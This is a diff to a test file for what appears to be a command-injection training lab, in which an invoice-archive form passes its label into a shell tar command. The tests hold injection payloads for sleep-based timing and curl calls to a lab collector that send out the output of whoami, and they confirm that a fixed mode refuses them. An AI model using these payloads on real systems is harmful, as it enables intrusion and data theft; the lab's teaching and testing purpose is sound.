@@ -1,7 +1,7 @@
 import { beforeEach, test } from "node:test";
 import assert from "node:assert/strict";
 import { gunzipSync } from "node:zlib";
-import { ORIGINS, clearCollector, clearIntranetTmp, collectorLog, compose, demoFences, getPage, inAttacker, intranetExec, postForm, readTrace, timed } from "./helpers.ts";
+import { ORIGINS, clearCollector, clearIntranetTmp, collectorLog, compose, demoFences, getPage, intranetExec, postForm, readTrace, timed } from "./helpers.ts";
 
 // cmdi-blind: Finance's invoice archive pastes the label into `tar -czf /tmp/archives/<label>.tar.gz …`
 // and runs it in a shell. The page says only "ready" or "couldn't create": no command output.
@@ -12,11 +12,12 @@ const archive = (mode: string, label: string, month = "2026-10") => postForm(bas
 const READY = /<p class="ready" role="status">Your archive is ready/;
 const FAILED = /We couldn(&#039;|')t create the archive\./;
 const REFUSED = "Use letters, digits, - and _ in the label.";
-const CALLED_BACK = /GET \/c\?u=www-data/;
+/** The intranet server's call to the collector, as the loot/oob page draws it: its path and its address. */
+const CALLED_BACK = (mode: string) => new RegExp(`GET /oob/${mode}/www-data from=10\\.68\\.0\\.13 `);
 const SLEEP = "x; sleep 3 #";
-const OOB_VULNERABLE = 'x; curl -s "http://10.68.0.20:8000/c?u=$(whoami)" #';
+const OOB_VULNERABLE = "x; curl -s http://10.68.0.20:8000/oob/vulnerable/$(whoami) #";
 const SLEEP_SUB = "$(sleep 3)";
-const OOB_NAIVE = "$(curl -s http://10.68.0.20:8000/c?u=$(whoami))";
+const OOB_NAIVE = "$(curl -s http://10.68.0.20:8000/oob/naive/$(whoami))";
 
 const waitForCollector = async (re: RegExp, ms = 5000): Promise<void> => {
   const deadline = Date.now() + ms;
@@ -112,7 +113,7 @@ test("vulnerable: a sleep payload's trace says finished after 3.x s", async () =
 test("vulnerable: the server calls the attacker's collector", async () => {
   const r = await archive("vulnerable", OOB_VULNERABLE);
   assert.doesNotMatch(r.text, /www-data/, "the page shows nothing");
-  await waitForCollector(CALLED_BACK);
+  await waitForCollector(CALLED_BACK("vulnerable"));
 });
 
 test("naive: quotes stop the semicolon but not $( )", async () => {
@@ -124,9 +125,9 @@ test("naive: quotes stop the semicolon but not $( )", async () => {
   assert.ok(sub.ms >= 3000, `$( ) ${sub.ms} ms`);
   await archive("naive", OOB_VULNERABLE);
   await new Promise((r) => setTimeout(r, 1000));
-  assert.doesNotMatch(await collectorLog(), /\/c\?/, "the quoted ; payload never runs curl");
+  assert.doesNotMatch(await collectorLog(), /\/oob\/(vulnerable|naive)\//, "the quoted ; payload never runs curl (the attacker's own healthcheck logs /oob/health)");
   await archive("naive", OOB_NAIVE);
-  await waitForCollector(CALLED_BACK);
+  await waitForCollector(CALLED_BACK("naive"));
   await readTrace(
     "cmdi-blind",
     (e) => e["kind"] === "shell" && e["mode"] === "naive" && e["detail"] === 'mkdir -p /tmp/archives && tar -czf "/tmp/archives/$(sleep 3).tar.gz" -C /var/www/data/invoices 2026-10',
@@ -147,7 +148,7 @@ test("fixed: every payload is refused fast and the collector stays quiet", async
   const odd = await postForm(base("fixed"), { month: "2026-10", "label[]": "x" });
   assert.equal(odd.status, 400, "a non-string label");
   await new Promise((r) => setTimeout(r, 1000));
-  assert.doesNotMatch(await collectorLog(), /\/c\?/);
+  assert.doesNotMatch(await collectorLog(), /\/oob\/(vulnerable|naive|fixed)\//);
   const ok = await archive("fixed", "october-close", "2026-09");
   assert.match(ok.text, READY);
   await readTrace(
@@ -192,18 +193,18 @@ test("vulnerable and naive: a month outside the list is refused before any comma
   }
 });
 
-test("the lesson's attacker-terminal fences reach the collector", async () => {
-  const fences = await demoFences("A03/command-injection/blind.md");
-  const reads = fences.filter((f) => f.includes("/log.txt"));
-  assert.ok(reads.length >= 2 && fences.length > reads.length + 1, "an out-of-band step for Vulnerable and Naive, each followed by a log read");
-  for (const fence of fences) {
-    assert.ok(!fence.includes("\n"), "one line");
-    const r = await inAttacker([fence]);
-    assert.equal(r.code, 0, `${fence}: ${r.stderr}`);
-    if (fence.includes("/log.txt")) {
-      assert.match(r.stdout, CALLED_BACK, `${fence}: ${r.stdout}`);
-      assert.doesNotMatch(r.stdout, /u=kali/, "whoami ran on the intranet, not in the attacker's shell");
-      await clearCollector();
-    }
+test("the lesson's Demo is the Victim pane only, and its Callbacks page shows each mode's call back", { timeout: 60_000 }, async () => {
+  const lesson = "A03/command-injection/blind.md";
+  assert.deepEqual(await demoFences(lesson), [], "no attacker-terminal step");
+  assert.deepEqual(await demoFences(lesson, "victim"), [SLEEP, OOB_VULNERABLE, SLEEP_SUB, OOB_NAIVE, SLEEP]);
+  assert.deepEqual(await demoFences(lesson, "attacker-web"), ["loot/oob", "loot/oob"]);
+  for (const [mode, label] of [["vulnerable", OOB_VULNERABLE], ["naive", OOB_NAIVE]] as const) {
+    await archive(mode, label);
+    await waitForCollector(CALLED_BACK(mode));
+    const page = await getPage(`${ORIGINS.collector}/loot/oob/${mode}`);
+    assert.equal(page.status, 200, mode);
+    assert.match(page.text, new RegExp(`/oob/${mode}/www-data</td>`), mode);
+    assert.match(page.text, /10\.68\.0\.13/, mode);
+    assert.doesNotMatch(page.text, /\/oob\/[a-z]+\/kali/, "whoami ran on the intranet, not in the attacker's shell");
   }
 });
